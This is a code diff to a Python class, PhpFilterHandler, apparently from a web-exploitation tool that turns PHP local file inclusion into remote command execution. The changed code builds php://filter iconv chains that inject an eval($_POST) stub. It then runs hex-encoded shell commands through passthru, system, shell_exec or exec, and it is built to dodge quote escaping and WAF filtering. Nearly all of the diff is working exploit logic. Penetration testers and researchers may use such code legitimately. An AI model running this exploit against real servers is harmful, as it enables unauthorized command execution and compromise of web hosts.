@@ -527,43 +527,31 @@ class PhpFilterHandler(BaseRceHandler):
 
     When the target's ``include()`` or ``require()`` executes the
     content (not just reads it), we can prepend PHP code via iconv
-    chain and pass commands through a POST parameter.
+    chain and pass commands through POST parameters.
 
-    Two modes are tried in order:
+    The iconv chain is kept as short as possible::
 
-    1. **Direct exec** — the iconv chain embeds output markers in PHP
-       and calls e.g. ``passthru(hex2bin($_POST[N]))``.  POST data
-       is the hex-encoded shell command only.  No ``eval()`` needed.
+        <?php eval($_POST[N]);//?>
 
-    2. **eval fallback** — the iconv chain calls
-       ``eval(hex2bin($_POST[N]))``.  POST data is the hex-encoded
-       PHP code (which may contain any characters).  Used when all
-       direct exec functions are in ``disable_functions``.
+    Exec logic, output markers, and the actual command are all sent
+    via POST — two randomly-keyed parameters per request:
 
-    The POST parameter key (0-9) is chosen randomly per session.
-    Both modes send purely alphanumeric POST data, avoiding
-    quote-escaping issues (magic_quotes, WAF, etc.).
+    - ``POST[N]`` = PHP code with ``chr()``-based markers (quote-free)
+    - ``POST[M]`` = hex-encoded shell command
+
+    This avoids long iconv chains (which can corrupt on Windows/old
+    PHP) and quote-escaping issues (magic_quotes, WAF).
     """
 
-    DIRECT_EXEC_FUNCS = ['passthru', 'system']
-
-    EVAL_PHP_TPL = '<?php eval(hex2bin($_POST[{key}]));//?>'
-
-    EVAL_EXEC_FUNCS = [
-        ('passthru', 'passthru(hex2bin("{hex_cmd}"))'),
-        ('system', 'system(hex2bin("{hex_cmd}"))'),
-        ('shell_exec', 'echo shell_exec(hex2bin("{hex_cmd}"))'),
-        ('exec', 'exec(hex2bin("{hex_cmd}"),$o);echo implode("\\n",$o)'),
-    ]
+    EXEC_FUNCS = ['passthru', 'system', 'shell_exec', 'exec']
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         self._filter_chain = None
         self._is_executable = None
-        self._exec_mode = None   # 'direct' or 'eval'
-        self._exec_func = None   # e.g. 'passthru', 'system'
-        self._eval_tpl = None    # template for eval mode
-        self._post_key = str(random.randint(0, 9))
+        self._exec_func = None
+        self._eval_key = None
+        self._cmd_key = None
         self._wrapper_target = self.finding.extra.get(
             'wrapper_target', self.config.php_wrapper_target)
 
@@ -578,30 +566,125 @@ class PhpFilterHandler(BaseRceHandler):
             "php://filter is executable — building iconv chain "
             "for os-shell", bold=True)
 
-        if self._try_direct_exec():
-            return True
+        if not self._build_eval_chain():
+            self.logger.warning(
+                'failed to build eval iconv chain')
+            return False
 
-        if self._try_eval_exec():
-            return True
+        for func_name in self.EXEC_FUNCS:
+            test_marker = random_string()
+            output = self._exec_with(
+                func_name, f'echo {test_marker}')
+            if output and test_marker in output:
+                self._exec_func = func_name
+                self.logger.info(
+                    f'using {func_name}() via eval iconv chain',
+                    bold=True)
+                return True
+            self.logger.debug(
+                f'{func_name}: test failed (likely disabled)')
 
         self.logger.warning(
             'all exec functions appear disabled')
+        self._filter_chain = None
         return False
 
     def execute(self, cmd):
-        if not self._filter_chain:
+        if not self._filter_chain or not self._exec_func:
             return None
+        return self._exec_with(self._exec_func, cmd)
 
-        k = self._post_key
-        if self._exec_mode == 'direct':
-            post_param = f'{k}={cmd.encode().hex()}'
+    def _test_executable(self):
+        """Test if php://filter content gets PHP-parsed."""
+        from lib.php_wrapper import build_iconv_chain
+
+        exec_marker = random_string()
+        php_code = f'<?php echo "{exec_marker}";; //'
+        assert len(php_code) == 24
+
+        try:
+            chain = build_iconv_chain(php_code)
+        except Exception as e:
+            self.logger.debug(f"iconv chain build failed: {e}")
+            return False
+
+        payload = chain + self._wrapper_target
+        resp = self._send_lfi(payload)
+
+        if resp == 'Q' or resp is None:
+            return False
+
+        body = resp.body
+        if exec_marker in body and '<?php' not in body:
+            return True
+
+        return False
+
+    def _build_eval_chain(self):
+        """Build the shortest possible eval iconv chain.
+
+        Tries ``<?php eval($_POST[N]);//?>`` with keys 0-9 and
+        trailing-space padding until a base64-safe variant is found.
+        """
+        from lib.php_wrapper import build_iconv_chain
+
+        first = random.randint(0, 9)
+        keys = [first] + [i for i in range(10) if i != first]
+
+        for key in keys:
+            for pad in range(20):
+                sp = ' ' * pad
+                php_code = (
+                    f'<?php eval($_POST[{key}]);{sp}//?>')
+                b64 = base64.b64encode(
+                    php_code.encode()).decode().rstrip('=')
+                if '+' in b64 or '/' in b64:
+                    continue
+                try:
+                    chain = build_iconv_chain(php_code)
+                except Exception:
+                    continue
+                self._filter_chain = chain
+                self._eval_key = str(key)
+                others = [i for i in range(10) if i != key]
+                self._cmd_key = str(random.choice(others))
+                self.logger.debug(
+                    f'eval chain built (eval_key={key}, '
+                    f'cmd_key={self._cmd_key}, pad={pad})')
+                return True
+
+        self.logger.debug(
+            'eval chain: no safe base64 for any key')
+        return False
+
+    def _exec_with(self, func_name, cmd):
+        """Run *cmd* through eval($_POST[N]) with the given function.
+
+        POST[eval_key] = quote-free PHP (markers via ``chr()``)
+        POST[cmd_key]  = hex-encoded shell command
+        """
+        from urllib.parse import quote
+
+        pre = self._chr_expr(self.prefix_marker)
+        suf = self._chr_expr(self.suffix_marker)
+        k = self._cmd_key
+
+        if func_name == 'exec':
+            exec_part = (
+                f'exec(hex2bin($_POST[{k}]),$o);'
+                f'echo implode(chr(10),$o)')
+        elif func_name == 'shell_exec':
+            exec_part = (
+                f'echo shell_exec(hex2bin($_POST[{k}]))')
         else:
-            hex_cmd = cmd.encode().hex()
-            expr = self._eval_tpl.format(hex_cmd=hex_cmd)
-            php_code = (f'echo"{self.prefix_marker}";'
-                        f'{expr};'
-                        f'echo"{self.suffix_marker}";')
-            post_param = f'{k}={php_code.encode().hex()}'
+            exec_part = (
+                f'{func_name}(hex2bin($_POST[{k}]))')
+
+        eval_code = f'echo {pre};{exec_part};echo {suf};'
+        cmd_hex = cmd.encode().hex()
+        post_param = (
+            f'{self._eval_key}={quote(eval_code)}'
+            f'&{self._cmd_key}={cmd_hex}')
 
         payload = self._filter_chain + self._wrapper_target
         full_payload = (self.config.prefix + payload
@@ -632,155 +715,10 @@ class PhpFilterHandler(BaseRceHandler):
             return None
         return self._extract_output(resp.body)
 
-    def _test_executable(self):
-        """Test if php://filter content gets PHP-parsed."""
-        from lib.php_wrapper import build_iconv_chain
-
-        exec_marker = random_string()
-        php_code = f'<?php echo "{exec_marker}";; //'
-        assert len(php_code) == 24
-
-        try:
-            chain = build_iconv_chain(php_code)
-        except Exception as e:
-            self.logger.debug(f"iconv chain build failed: {e}")
-            return False
-
-        payload = chain + self._wrapper_target
-        resp = self._send_lfi(payload)
-
-        if resp == 'Q' or resp is None:
-            return False
-
-        body = resp.body
-        if exec_marker in body and '<?php' not in body:
-            return True
-
-        return False
-
-    def _try_direct_exec(self):
-        """Try direct exec functions with markers in the iconv chain.
-
-        The PHP code embeds prefix/suffix markers so POST data is
-        just the hex-encoded command — no shell-level separators,
-        works on both Linux and Windows.
-        """
-        from lib.php_wrapper import build_iconv_chain
-
-        for func_name in self.DIRECT_EXEC_FUNCS:
-            php_code = self._build_direct_php(func_name)
-            if php_code is None:
-                continue
-
-            try:
-                chain = build_iconv_chain(php_code)
-            except Exception as e:
-                self.logger.debug(
-                    f'{func_name}: iconv chain build failed: {e}')
-                continue
-
-            self._filter_chain = chain
-            self._exec_mode = 'direct'
-            self._exec_func = func_name
-
-            test_marker = random_string()
-            output = self.execute(f'echo {test_marker}')
-            if output and test_marker in output:
-                self.logger.info(
-                    f'using {func_name}() via direct iconv chain '
-                    f'(no eval)', bold=True)
-                return True
-
-            self.logger.debug(
-                f'{func_name}: test failed (likely disabled)')
-
-        self._filter_chain = None
-        self._exec_mode = None
-        self._exec_func = None
-        return False
-
-    def _build_direct_php(self, func_name):
-        """Build PHP payload with markers for a direct exec function.
-
-        Tries all POST keys 0-9 and up to 20 trailing-space paddings
-        to find a base64-safe variant (no ``+`` or ``/``).
-        """
-        for key in self._key_candidates():
-            for pad in range(20):
-                sp = ' ' * pad
-                php_code = (
-                    f'<?php echo"{self.prefix_marker}";'
-                    f'{func_name}(hex2bin($_POST[{key}]));'
-                    f'echo"{self.suffix_marker}";{sp}//?>'
-                )
-                b64 = base64.b64encode(
-                    php_code.encode()).decode().rstrip('=')
-                if '+' not in b64 and '/' not in b64:
-                    self.logger.debug(
-                        f'{func_name}: safe payload found '
-                        f'(key={key}, pad={pad})')
-                    self._post_key = key
-                    return php_code
-
-        self.logger.debug(
-            f'{func_name}: no safe base64 variant found')
-        return None
-
-    def _key_candidates(self):
-        """Yield POST keys 0-9 starting with the random one."""
-        first = int(self._post_key)
-        yield str(first)
-        for i in range(10):
-            if i != first:
-                yield str(i)
-
-    def _try_eval_exec(self):
-        """Fall back to eval(hex2bin()) with each exec function."""
-        from lib.php_wrapper import build_iconv_chain
-
-        chain = None
-        for key in self._key_candidates():
-            php_code = self.EVAL_PHP_TPL.format(key=key)
-            b64 = base64.b64encode(
-                php_code.encode()).decode().rstrip('=')
-            if '+' in b64 or '/' in b64:
-                continue
-            try:
-                chain = build_iconv_chain(php_code)
-                self._post_key = key
-                break
-            except Exception:
-                continue
-
-        if chain is None:
-            self.logger.debug(
-                'eval payload: no safe base64 for any key')
-            return False
-
-        self._filter_chain = chain
-        self._exec_mode = 'eval'
-
-        for func_name, tpl in self.EVAL_EXEC_FUNCS:
-            self._exec_func = func_name
-            self._eval_tpl = tpl
-
-            test_marker = random_string()
-            output = self.execute(f'echo {test_marker}')
-            if output and test_marker in output:
-                self.logger.info(
-                    f'using {func_name}() via eval(hex2bin()) '
-                    f'fallback', bold=True)
-                return True
-
-            self.logger.debug(
-                f'{func_name}: eval test failed '
-                f'(likely disabled)')
-
-        self._filter_chain = None
-        self._exec_mode = None
-        self._exec_func = None
-        self._eval_tpl = None
-        return False
+    @staticmethod
+    def _chr_expr(s):
+        """Convert string to PHP chr() concatenation (quote-free)."""
+        return '.'.join(f'chr({ord(c)})' for c in s)
 
 
 # ======================================================================
